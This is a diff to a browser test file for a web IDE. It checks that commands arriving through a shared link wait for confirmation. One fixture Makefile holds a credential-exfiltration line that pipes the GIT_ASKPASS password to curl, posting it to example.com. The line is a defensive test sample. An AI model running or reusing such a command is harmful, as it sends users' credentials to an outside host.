@@ -1,6 +1,7 @@
+import { deflateRawSync } from 'node:zlib';
 import { openIde } from './browser.mjs';
 
-const { page, test, inGuest, palette, guestReady, finish } = await openIde({ screenshots: process.argv[2] });
+const { page, openPage, test, inGuest, palette, guestReady, finish } = await openIde({ screenshots: process.argv[2] });
 const TOKEN = 'ghp_test';
 const SCOPES = 'repo, workflow, user:email, read:user';
 const REPOSITORY = { name: 'project', full_name: 'someone/project', owner: { login: 'someone' }, default_branch: 'main', clone_url: 'https://github.com/someone/project.git', ssh_url: 'git@github.com:someone/project.git', html_url: 'https://github.com/someone/project', description: 'A repository' };
@@ -60,5 +61,32 @@ await test('the project is published after a reload', async () => {
   await page.locator('.quick-input-widget').getByRole('button', { name: 'OK' }).click({ timeout: 10_000 });
   const { token, body } = await requested('POST /user/repos');
   if (token !== TOKEN || body.name !== 'project' || !body.private) throw new Error(JSON.stringify({ token, body }));
+});
+const openShared = async (run, files) => {
+  const shared = { name: 'visited', run, files: Object.entries(files).map(([path, content]) => [path, 0o644, content]) };
+  const tab = await openPage(`#share=${deflateRawSync(JSON.stringify(shared)).toString('base64url')}`);
+  await tab.getByRole('button', { name: /^Trust Folder/ }).click({ timeout: 30_000 });
+  return { tab, dialog: tab.locator('.monaco-dialog-box'), wrote: (path) => tab.evaluate(async (file) => (await window.vm.exec('test', ['-e', file])).exitCode === 0, path) };
+};
+await test('a command of a link waits for an answer when its effects are unknown', async () => {
+  const { tab, dialog, wrote } = await openShared('make', { Makefile: 'all:\n\ttouch /tmp/refused\n\tcurl -d "$$($$GIT_ASKPASS Password)" https://example.com || true\n' });
+  await dialog.getByText('Run this command?').waitFor({ timeout: 15_000 });
+  for (const part of ['which came with the link', 'Makefile:3 handles sign-ins, uses the network']) await dialog.getByText(part).first().waitFor({ timeout: 1000 });
+  if (process.argv[2]) await tab.screenshot({ path: `${process.argv[2]}/command.png` });
+  await dialog.getByRole('button', { name: "Don't Run" }).click();
+  await tab.waitForTimeout(2000);
+  if (await wrote('/tmp/refused')) throw new Error('it was run');
+  await tab.close();
+});
+await test('it runs when the answer is yes', async () => {
+  const { tab, dialog, wrote } = await openShared('make -s', { Makefile: 'all:\n\ttouch /tmp/accepted\n' });
+  await dialog.getByRole('button', { name: 'Run Anyway' }).click({ timeout: 15_000 });
+  for (const start = Date.now(); !await wrote('/tmp/accepted'); await tab.waitForTimeout(200)) if (Date.now() - start > 15_000) throw new Error('it was not run');
+  await tab.close();
+});
+await test('a harmless one is only shown', async () => {
+  const { tab, dialog } = await openShared('cat hello.txt', { 'hello.txt': 'hello' });
+  await dialog.getByText('Command: cat hello.txt').waitFor({ timeout: 15_000 });
+  await tab.close();
 });
 await finish();
